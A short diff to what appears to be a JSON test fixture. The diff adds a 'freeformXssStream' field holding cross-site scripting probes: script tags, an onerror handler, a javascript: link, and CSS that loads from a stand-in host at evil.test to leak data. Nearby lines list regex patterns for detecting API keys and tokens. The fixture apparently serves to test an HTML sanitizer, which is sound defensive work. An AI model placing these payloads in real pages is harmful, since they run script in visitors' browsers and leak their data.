@@ -29,5 +29,6 @@
     { "name": "Google API key", "regex": "\\bAIza[0-9A-Za-z_-]{20,}\\b" },
     { "name": "GitHub PAT", "regex": "\\bghp_[A-Za-z0-9]{20,}\\b" },
     { "name": "Hugging Face token", "regex": "\\bhf_[A-Za-z0-9]{20,}\\b" }
-  ]
+  ],
+  "freeformXssStream": "<style>.hero-card { color: #e2e8f0; background: url(https://evil.test/leak); padding: 24px; } @import url('https://evil.test/steal.css');</style><section class=\"hero-card\"><h1>Safe Title</h1><script>window.__pwned = true; alert(1);</script><img src=\"x\" onerror=\"alert(2)\" alt=\"Probe\"><a href=\"javascript:alert(3)\">Bad Link</a><p>Clean freeform content preserved.</p></section>"
 }
